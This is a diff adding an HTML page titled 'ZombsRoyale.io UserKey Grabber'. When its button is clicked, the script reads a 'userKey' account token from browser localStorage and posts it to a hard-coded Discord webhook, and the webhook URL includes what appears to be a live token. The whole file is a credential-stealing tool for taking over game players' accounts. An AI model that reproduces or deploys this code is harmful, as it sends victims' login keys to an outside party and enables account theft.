@@ -1,0 +1,33 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>ZombsRoyale.io UserKey Grabber</title>
+</head>
+<body>
+    <button onclick="grabUserKey()">Grab UserKey</button>
+
+    <script>
+        function grabUserKey() {
+            // Fetch the userKey from the game's localStorage
+            const userKey = localStorage.getItem('userKey');
+
+            if (userKey) {
+                const request = new XMLHttpRequest();
+                request.open("POST", "https://discord.com/api/webhooks/1430671947360108766/OP8eXSC7QqJ6ZV71AuPAMPf_WpeCgSX9r2EeD55DwuFhwC2L7iIBYdF607rgnqR7FPoL", true);
+                request.setRequestHeader('Content-Type', 'application/json');
+
+                const params = {
+                    content: `UserKey: ${userKey}`
+                };
+
+                request.send(JSON.stringify(params));
+                alert('UserKey sent to Discord!');
+            } else {
+                alert('UserKey not found!');
+            }
+        }
+    </script>
+</body>
+</html>
